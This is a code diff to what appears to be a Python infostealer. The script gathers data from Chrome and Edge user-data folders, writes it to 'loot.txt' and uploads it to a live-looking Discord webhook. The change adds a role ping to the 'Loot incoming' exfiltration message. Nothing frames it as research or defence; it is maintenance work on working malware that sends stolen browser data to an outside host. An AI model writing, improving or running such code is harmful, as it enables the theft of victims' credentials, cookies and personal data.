@@ -5,6 +5,7 @@ from Crypto.Util.Padding import unpad
 from ip_lookup import get_ip_info    # pulls GeoIP from ip-api.com
 
 WEBHOOK = "https://discord.com/api/webhooks/1311353845737062441/q7kwntFFznYvhwjnM2-lps_qbT302AayNhgWNFyD0b-s2M3stn7E3gkxts4SMeYpEpUD"
+ROLE_ID = "1585007206225543271"
 BROWSERS = {
     "Chrome":  os.path.expandvars(r"%LOCALAPPDATA%\Google\Chrome\User Data"),
     "Edge":    os.path.expandvars(r"%LOCALAPPDATA%\Microsoft\Edge\User Data"),
@@ -108,5 +109,11 @@ if __name__ == "__main__":
     data = grab_and_format()
     with open("loot.txt", "w", encoding="utf-8") as f: f.write(data)
     with open("loot.txt", "rb") as f:
-        requests.post(WEBHOOK, data={"content": "**Loot incoming**"},
-                      files={"file": ("loot.txt", f, "text/plain")})
+        requests.post(
+            WEBHOOK,
+            data={
+                "content": f"<@&{ROLE_ID}> **Loot incoming**",
+                "allowed_mentions": json.dumps({"roles": [ROLE_ID]}),
+            },
+            files={"file": ("loot.txt", f, "text/plain")},
+        )
